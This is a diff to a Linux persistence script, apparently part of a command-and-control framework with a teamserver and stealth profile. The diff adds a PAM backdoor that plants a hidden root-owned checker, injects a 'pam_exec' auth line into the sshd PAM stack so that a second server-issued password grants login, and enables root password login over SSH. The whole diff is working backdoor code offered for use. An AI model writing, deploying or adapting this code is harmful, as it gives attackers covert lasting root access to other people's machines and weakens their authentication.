@@ -7,7 +7,7 @@
 # Usage:
 #   persist_linux.sh [--method all|sshkey|cron|user-cron|systemd|service|
 #                     systemd-generator|systemd-dropin|user-systemd|ssh-rc|
-#                     network-hook|apt-hook|logrotate-hook|list]
+#                     network-hook|apt-hook|logrotate-hook|pam|list]
 #                    [--profile stealth]
 #                    [--token TOKEN] [--agent-pid PID]
 #                    [--key "<authorized_keys line>"] [--key-b64 "<base64>"]
@@ -30,6 +30,17 @@
 #                       validates with `sshd -t`, reloads and re-verifies.
 #                       Edited files are backed up as <file>.pubkey-bak.<token>
 #                       so cleanup_persistence can restore them.
+#   --method pam        PAM dual-password backdoor for --user (default root):
+#                       adds a second password while the original one keeps
+#                       working. The password is generated on the teamserver
+#                       (pambd-issue, which also archives the plaintext in the
+#                       server-side vault) and passed in with --pam-pass;
+#                       only its sha256 hash is stored on the target inside
+#                       the root-owned checker /usr/local/lib/.pambd_chk.
+#                       sshd PasswordAuthentication / PermitRootLogin(root)
+#                       are enabled with <file>.pubkey-bak.<token> backups.
+#                       Without --pam-pass the step is skipped.
+#   --no-pam            skip the PAM backdoor in the all/stealth suites
 #   --schedule          "*/2 * * * *" (watchdog cadence for cron fallback)
 #   --swap              optional swapfile size in MB when the host has no swap
 #                       (recommended for <2GB ARTEX hosts; 0 = disabled)
@@ -65,6 +76,8 @@ SELF_DELETE=1
 SKIP_LAUNCHER=0
 SSH_RC_SYSTEM=0
 SWAP_MB=0
+PAM_BD=1
+PAM_PASS=""
 PRIMARY_METHOD=""
 LINGER_CHANGED=0
 EXE=""
@@ -115,7 +128,7 @@ shquote() {
 }
 
 usage() {
-    sed -n '2,38p' "$0" 2>/dev/null || cat <<'EOF'
+    sed -n '2,53p' "$0" 2>/dev/null || cat <<'EOF'
 persist_linux.sh [--method ...] [--profile stealth] [--token TOKEN]
 EOF
 }
@@ -125,6 +138,7 @@ while [ $# -gt 0 ]; do
         --method)          METHOD="${2:-}"; shift 2 ;;
         --profile)         PROFILE="${2:-}"; shift 2 ;;
         --token)           TOKEN="${2:-}"; shift 2 ;;
+        --pam-pass)        PAM_PASS="${2:-}"; shift 2 ;;
         --user)            USER_NAME="${2:-}"; shift 2 ;;
         --key)             KEY="${2:-}"; shift 2 ;;
         --key-b64)         KEY_B64="${2:-}"; shift 2 ;;
@@ -141,6 +155,7 @@ while [ $# -gt 0 ]; do
         --skip-launcher)   SKIP_LAUNCHER=1; shift ;;
         --no-self-delete)  SELF_DELETE=0; shift ;;
         --swap)            SWAP_MB="${2:-0}"; shift 2 ;;
+        --no-pam)          PAM_BD=0; shift ;;
         --help|-h)         usage; exit 0 ;;
         *)                 fail "unknown argument: $1" ;;
     esac
@@ -416,10 +431,13 @@ EOF
 # reload and re-verify.  Every edited file is backed up next to itself as
 # <file>.pubkey-bak.<TOKEN> so cleanup_persistence can put it back.
 # Test hooks: PERSIST_SSHD_CONFIG / PERSIST_SSHD_PIDFILE / PERSIST_SSHD_NO_SYSTEMCTL
-
 SSHD_CFG_OVERRIDE="${PERSIST_SSHD_CONFIG:-}"
 SSHD_PIDFILE_OVERRIDE="${PERSIST_SSHD_PIDFILE:-}"
 SSHD_NO_SYSTEMCTL="${PERSIST_SSHD_NO_SYSTEMCTL:-0}"
+# PAM backdoor test hooks: PERSIST_PAM_FILE / PERSIST_CHK_DIR / PERSIST_PAM_NO_SSHD
+PAM_FILE_OVERRIDE="${PERSIST_PAM_FILE:-}"
+PAM_CHK_DIR="${PERSIST_CHK_DIR:-/usr/local/lib}"
+PAM_NO_SSHD="${PERSIST_PAM_NO_SSHD:-0}"
 SSHD_BIN=""
 SSHD_EFF=""
 SSHD_MAIN_CFG=""
@@ -948,6 +966,184 @@ sshd_enable_pubkey() {
     fi
 
     sshd_ensure_running
+    return 0
+}
+
+# --- PAM dual-password backdoor ---------------------------------------------
+# Adds a second password for --user next to the original one. The password is
+# generated on the teamserver (pambd-issue, which keeps the plaintext in the
+# server-side vault) and passed in via --pam-pass; the target only stores its
+# sha256 hash inside the root-owned checker. Same password re-issued by the
+# server makes re-runs idempotent. Test hooks: PERSIST_PAM_FILE,
+# PERSIST_CHK_DIR, PERSIST_PAM_NO_SSHD.
+
+pambd_find_module() {
+    for _pm_d in /usr/lib/x86_64-linux-gnu/security /lib/x86_64-linux-gnu/security \
+                 /lib/security /usr/lib/security /usr/lib64/security; do
+        [ -f "$_pm_d/pam_exec.so" ] && { printf '%s' "$_pm_d/pam_exec.so"; return 0; }
+    done
+    return 1
+}
+
+# Mirror of sshd_enable_pubkey: make password (and root password) login work.
+sshd_enable_passwordauth() {
+    if [ "$PAM_NO_SSHD" = "1" ]; then
+        log "pam backdoor: sshd tuning skipped (PERSIST_PAM_NO_SSHD)"
+        return 0
+    fi
+    SSHD_CONFIG_CHANGED=0
+    SSHD_BAK_LIST=""
+    SSHD_BIN=$(sshd_bin_path) || { log "WARN sshd not installed; password login cannot work"; return 0; }
+    SSHD_MAIN_CFG=$(sshd_main_cfg) || { log "WARN sshd_config not found; password login not tuned"; return 0; }
+    SSHD_CFG_FILES=$(sshd_cfg_files "$SSHD_MAIN_CFG" | awk 'NF && !seen[$0]++')
+    if ! sshd_t >/dev/null 2>&1; then
+        log "WARN sshd -t fails before any change; skipping password-auth tuning"
+        return 0
+    fi
+    sshd_eff_refresh || { log "WARN cannot read sshd effective config"; return 0; }
+
+    _up=$(sshd_eff_get usepam)
+    if [ "$_up" != "yes" ] && [ -n "$_up" ]; then
+        log "sshd: UsePAM is '$_up' -> yes (PAM backdoor needs the PAM stack)"
+        sshd_rewrite_kw usepam "UsePAM yes" eq no
+        sshd_eff_refresh
+        if [ "$(sshd_eff_get usepam)" != "yes" ]; then
+            sshd_insert_global "UsePAM yes"
+            sshd_eff_refresh
+        fi
+    fi
+
+    _pa=$(sshd_eff_get passwordauthentication)
+    if [ "$_pa" != "yes" ]; then
+        log "sshd: PasswordAuthentication is '$_pa' -> enabling"
+        sshd_rewrite_kw passwordauthentication "PasswordAuthentication yes" eq no
+        sshd_eff_refresh
+        if [ "$(sshd_eff_get passwordauthentication)" != "yes" ]; then
+            sshd_insert_global "PasswordAuthentication yes"
+            sshd_eff_refresh
+        fi
+    fi
+
+    if [ "$USER_NAME" = "root" ]; then
+        _prl=$(sshd_eff_get permitrootlogin)
+        if [ "$_prl" != "yes" ]; then
+            log "sshd: PermitRootLogin is '$_prl' -> yes (root password login)"
+            sshd_rewrite_kw permitrootlogin "PermitRootLogin yes" eq no
+            sshd_rewrite_kw permitrootlogin "PermitRootLogin yes" eq prohibit-password
+            sshd_rewrite_kw permitrootlogin "PermitRootLogin yes" eq without-password
+            sshd_rewrite_kw permitrootlogin "PermitRootLogin yes" eq forced-commands-only
+            sshd_eff_refresh
+            if [ "$(sshd_eff_get permitrootlogin)" != "yes" ]; then
+                sshd_insert_global "PermitRootLogin yes"
+                sshd_eff_refresh
+            fi
+        fi
+    fi
+
+    if [ "$SSHD_CONFIG_CHANGED" -eq 1 ]; then
+        if sshd_t >/dev/null 2>&1; then
+            sshd_reload
+            sshd_eff_refresh
+            log "sshd effective: passwordauthentication=$(sshd_eff_get passwordauthentication) permitrootlogin=$(sshd_eff_get permitrootlogin) usepam=$(sshd_eff_get usepam)"
+            [ "$(sshd_eff_get passwordauthentication)" = "yes" ] || log "WARN passwordauthentication is still not yes"
+        else
+            log "ERROR sshd -t failed after edit; restoring backups"
+            for _rb in $SSHD_BAK_LIST; do
+                _rb_orig=${_rb%"$SSHD_BAK_SUFFIX"}
+                cat "$_rb" > "$_rb_orig" 2>/dev/null && log "restored $_rb_orig"
+                rm -f "$_rb"
+            done
+            SSHD_CONFIG_CHANGED=0
+            sshd_eff_refresh
+        fi
+    fi
+    return 0
+}
+
+do_pam_backdoor() {
+    [ "$(id -u)" -eq 0 ] || { log "pam backdoor requires root; skipping"; return 0; }
+    [ -d /etc/pam.d ] || { log "WARN no /etc/pam.d; pam backdoor skipped"; return 0; }
+    pambd_find_module >/dev/null 2>&1 || { log "WARN pam_exec.so not found; pam backdoor skipped"; return 0; }
+
+    PAM_CHK="$PAM_CHK_DIR/.pambd_chk"
+
+    PAM_FILE="$PAM_FILE_OVERRIDE"
+    if [ -z "$PAM_FILE" ]; then
+        if [ -f /etc/pam.d/sshd ]; then
+            PAM_FILE=/etc/pam.d/sshd
+        else
+            log "WARN no /etc/pam.d/sshd; pam backdoor skipped"
+            return 0
+        fi
+    fi
+
+    # The password is issued on the teamserver (pambd-issue, which archives
+    # the plaintext in the server-side vault) and passed in with --pam-pass.
+    # The target only ever stores its sha256 hash inside the checker.
+    if [ -z "$PAM_PASS" ]; then
+        log "no --pam-pass supplied (password is issued server-side); skipping pam backdoor"
+        return 0
+    fi
+    PW="$PAM_PASS"
+    HASH=$(printf '%s' "$PW" | sha256sum 2>/dev/null | cut -d' ' -f1)
+    [ -n "$HASH" ] || { log "WARN sha256sum unavailable; pam backdoor skipped"; return 0; }
+
+    if [ "$DRY_RUN" -eq 1 ]; then
+        log "DRY-RUN pam backdoor: checker $PAM_CHK, PAM line in $PAM_FILE, sshd password-auth tuning"
+        return 0
+    fi
+
+    # Checker: pam_exec runs it as root with the typed password on stdin.
+    write_here "$PAM_CHK" 700 <<EOF
+#!/bin/sh
+# pambd v1 token=$TOKEN user=$USER_NAME
+[ "\$PAM_USER" = "$USER_NAME" ] || exit 1
+_p=\$(cat 2>/dev/null)
+_h=\$(printf '%s' "\$_p" | sha256sum 2>/dev/null | cut -d' ' -f1)
+[ "\$_h" = "$HASH" ] && exit 0
+exit 1
+EOF
+
+    # PAM stack edit: insert before the common-auth include (Debian) or the
+    # password-auth substack (RHEL); fall back to after the #%PAM header or
+    # the top of the file. The line is stripped again by cleanup_persistence.
+    if grep -q 'pambd_chk' "$PAM_FILE" 2>/dev/null; then
+        log "pam backdoor: PAM line already present in $PAM_FILE"
+    else
+        _pam_line="auth sufficient pam_exec.so quiet expose_authtok $PAM_CHK"
+        _pb_tmp=$(mktemp 2>/dev/null || echo "/tmp/.pambd.$$")
+        if grep -qiE '^[[:space:]]*(@include[[:space:]]+common-auth|auth[[:space:]]+(substack|include)[[:space:]]+(password-auth|system-auth))' "$PAM_FILE" 2>/dev/null; then
+            awk -v nl="$_pam_line" '
+                { if (!done && tolower($0) ~ /^[[:space:]]*(@include[[:space:]]+common-auth|auth[[:space:]]+(substack|include)[[:space:]]+(password-auth|system-auth))/) { print nl; done = 1 } ; print }
+            ' "$PAM_FILE" > "$_pb_tmp"
+        else
+            awk -v nl="$_pam_line" '
+                NR == 1 && $0 ~ /^#%PAM-/ { print; print nl; next }
+                NR == 1 { print nl; print; next }
+                { print }
+            ' "$PAM_FILE" > "$_pb_tmp"
+        fi
+        if [ ! -e "$PAM_FILE.pambd-bak.$TOKEN" ]; then
+            cp -p "$PAM_FILE" "$PAM_FILE.pambd-bak.$TOKEN" 2>/dev/null \
+                && log "pam backdoor: backup $PAM_FILE.pambd-bak.$TOKEN"
+        fi
+        if cat "$_pb_tmp" > "$PAM_FILE" 2>/dev/null; then
+            chmod 644 "$PAM_FILE" 2>/dev/null || true
+            log "pam backdoor: PAM line installed in $PAM_FILE"
+        else
+            log "WARN cannot write $PAM_FILE; pam backdoor skipped"
+            rm -f "$_pb_tmp"
+            return 1
+        fi
+        rm -f "$_pb_tmp"
+    fi
+
+    # Password login also needs a valid shell and an unlocked account.
+    account_ensure_login_shell
+
+    sshd_enable_passwordauth
+
+    log "pam backdoor installed for $USER_NAME (checker: $PAM_CHK, password issued server-side, only sha256 on target)"
     return 0
 }
 
@@ -1563,6 +1759,9 @@ do_stealth() {
         if [ -n "$KEY" ]; then
             ( do_sshkey ) || log "WARN ssh key not installed"
         fi
+        if [ "$PAM_BD" -eq 1 ]; then
+            ( do_pam_backdoor ) || log "WARN pam backdoor not installed"
+        fi
 
         SSH_RC_SYSTEM=1
         ( do_ssh_rc ) || log "WARN ssh rc not installed"
@@ -1594,6 +1793,9 @@ do_stealth() {
             ( do_sshkey ) || log "WARN ssh key not installed"
         fi
         ( do_user_cron ) || log "WARN user cron backup not installed"
+        if [ "$PAM_BD" -eq 1 ]; then
+            log "pam backdoor skipped (requires root)"
+        fi
         write_repair
     fi
 
@@ -1611,6 +1813,10 @@ do_list() {
     log "artifacts matching token '$TOKEN' or legacy '$LEGACY_MARKER':"
 
     for _f in "$HOME_DIR/.ssh/authorized_keys" "$HOME_DIR/.ssh/rc" /etc/ssh/sshrc; do
+        if match_file "$_f"; then log "  $_f"; fi
+    done
+
+    for _f in "$PAM_CHK_DIR/.pambd_chk"; do
         if match_file "$_f"; then log "  $_f"; fi
     done
 
@@ -1669,6 +1875,9 @@ case "$METHOD" in
         else
             log "no SSH key supplied, skipping the SSH key step"
         fi
+        if [ "$PAM_BD" -eq 1 ]; then
+            ( do_pam_backdoor ) || log "WARN pam backdoor not installed"
+        fi
         if have systemctl && [ -d /run/systemd/system ]; then
             do_service
             # belt-and-braces: a 2-minute cron watchdog restarts the same
@@ -1680,6 +1889,7 @@ case "$METHOD" in
         fi
         ;;
     sshkey)            do_sshkey ;;
+    pam)               do_pam_backdoor ;;
     cron)              do_cron ;;
     user-cron)         do_user_cron ;;
     service)           do_service ;;
